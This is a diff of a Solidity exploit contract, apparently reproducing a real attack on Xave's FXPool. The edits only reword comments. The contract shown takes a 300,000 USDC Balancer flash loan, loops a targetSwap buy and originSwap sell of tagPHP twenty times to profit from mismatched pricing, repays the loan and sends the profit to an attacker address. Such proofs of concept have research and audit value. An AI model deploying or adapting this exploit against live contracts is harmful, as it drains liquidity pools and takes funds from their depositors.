@@ -6,11 +6,11 @@ pragma solidity 0.8.27;
 // V2 flash loan supplies all the USDC working capital, so the contract starts empty and the USDC
 // left after the loan is repaid is the profit.
 //
-// Xave's FXPool prices originSwap (exact in) and targetSwap (exact out) independently off the pool's
-// instant balances plus a Chainlink parity reference, with no check that the two directions agree.
-// On the live pre-exploit state a targetSwap buying tagPHP costs ~92.9% of what an originSwap selling
-// the same tagPHP back pays out, so a buy-then-sell round trip on the one pool nets a USDC spread.
-// Borrow 300,000 USDC, loop the round trip 20 times to skim the spread each pass, repay, keep the rest.
+// Xave's FXPool delegatecalls the Swaps library. When USDC pays, Swaps.targetSwap (exact out) runs
+// the pricing curve on the number of tagPHP bought instead of their USD value. On the live
+// pre-exploit state buying 2,000,000 tagPHP costs ~92.9% of their oracle value, while originSwap
+// (exact in) pays ~99.9% of it for the same tokens, so a buy-then-sell round trip gains USDC.
+// Borrow 300,000 USDC, loop the round trip 20 times, repay, keep the rest.
 
 interface IERC20 {
     function balanceOf(address) external view returns (uint256);
@@ -65,7 +65,7 @@ contract Exploit {
         // Borrow 300,000 USDC from the Balancer V2 Vault (no fee); the callback runs the round trips.
         BALANCER.flashLoan(address(this), tokens, amounts, "");
 
-        // After the loan is repaid inside the callback, the leftover USDC is the skimmed spread.
+        // After the loan is repaid inside the callback, the leftover USDC is the gain.
         uint256 profit = USDC.balanceOf(address(this));
         USDC.transfer(ATTACKER, profit);
     }
@@ -83,9 +83,9 @@ contract Exploit {
         uint256 dl = block.timestamp + 1000;
 
         for (uint256 i = 0; i < LOOPS; i++) {
-            // Buy exactly 2,000,000 PHP paying USDC at the targetSwap price (~92.9% of parity).
+            // Buy exactly 2,000,000 PHP paying USDC at the targetSwap price (~92.9% of oracle value).
             IFXPool(POOL).targetSwap(address(USDC), PHP, type(uint256).max, LOOP_TARGET, dl);
-            // Sell it straight back for USDC at the higher originSwap price - the spread is the profit.
+            // Sell it straight back for USDC at the originSwap price (~99.9%) - the difference is the profit.
             IFXPool(POOL).originSwap(PHP, address(USDC), LOOP_TARGET - 1, 0, dl);
         }
 
